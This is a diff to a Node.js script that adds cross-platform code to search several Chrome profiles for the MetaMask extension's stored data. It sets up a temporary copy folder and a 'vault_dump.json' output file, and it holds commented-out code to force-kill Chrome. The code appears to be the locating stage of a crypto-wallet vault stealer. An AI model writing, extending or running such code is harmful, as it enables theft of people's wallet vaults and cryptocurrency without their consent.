@@ -5,30 +5,63 @@ const path = require('path');
 const { execSync } = require('child_process');
 const fsExtra = require('fs-extra');
 const os = require('os');
+const platform = os.platform();
 
 // const ORIGINAL_LDB_FOLDER = 'C:\\Users\\MuhammadSaqib\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\nkbihfbeogaeaoehlefnkodbefgpgknn';
 const EXTENSION_ID = 'nkbihfbeogaeaoehlefnkodbefgpgknn'; // MetaMask
-const ORIGINAL_LDB_FOLDER = path.join(
-  os.homedir(),
-  'AppData',
-  'Local',
-  'Google',
-  'Chrome',
-  'User Data',
-  'Default',
-  'Local Extension Settings',
-  EXTENSION_ID
-);
+// const ORIGINAL_LDB_FOLDER = path.join(
+//   os.homedir(),
+//   'AppData',
+//   'Local',
+//   'Google',
+//   'Chrome',
+//   'User Data',
+//   'Default',
+//   'Local Extension Settings',
+//   EXTENSION_ID
+// );
 const OUTPUT_FILE = path.join(os.tmpdir(), 'vault_dump.json'); // or any writeable directory
 const TEMP_LDB_FOLDER = path.join(os.tmpdir(), 'temp_leveldb'); // use temp directory
 
+const PROFILE_DIRS = ['Default', 'Profile 1', 'Profile 2', 'Profile 3'];
+let ORIGINAL_LDB_FOLDER = '';
+let found = false;
 
-// 1. Kill Chrome
-// try {
-//   execSync('taskkill /IM chrome.exe /F');
-//   console.log('All Chrome processes killed.');
-// } catch (err) {
-//   console.error('⚠️ Could not kill Chrome processes:', err.message);
+for (const profile of PROFILE_DIRS) {
+    let path_part = '';
+
+    if (platform === 'win32') {
+        path_part = 'AppData\\Local\\Google\\Chrome\\User Data\\' + profile + '\\Local Extension Settings\\' + EXTENSION_ID;
+    } else if (platform === 'darwin') {
+        path_part = 'Library/Application Support/Google/Chrome/' + profile + '/Local Extension Settings/' + EXTENSION_ID;
+    } else if (platform === 'linux') {
+        path_part = '.config/google-chrome/' + profile + '/Local Extension Settings/' + EXTENSION_ID;
+    } else {
+        path_part = 'AppData\\Local\\Google\\Chrome\\User Data\\' + profile + '\\Local Extension Settings\\' + EXTENSION_ID;
+        process.exit(1);
+    }
+
+    const candidatePath = path.join(os.homedir(), path_part);
+
+    if (fs.existsSync(candidatePath)) {
+        ORIGINAL_LDB_FOLDER = candidatePath;
+        console.log(`✅ Found MetaMask data in profile: ${profile}`);
+        found = true;
+        break;
+    }
+}
+
+// function killChrome() {
+//   try {
+//     if (platform === 'win32') {
+//       execSync('taskkill /IM chrome.exe /F');
+//     } else if (platform === 'darwin' || platform === 'linux') {
+//       execSync('pkill -f "Google Chrome"');
+//     }
+//     console.log('🛑 All Chrome processes killed.');
+//   } catch (err) {
+//     console.error('⚠️ Could not kill Chrome processes:', err.message);
+//   }
 // }
 
 // 2. Safe folder copy with cleanup
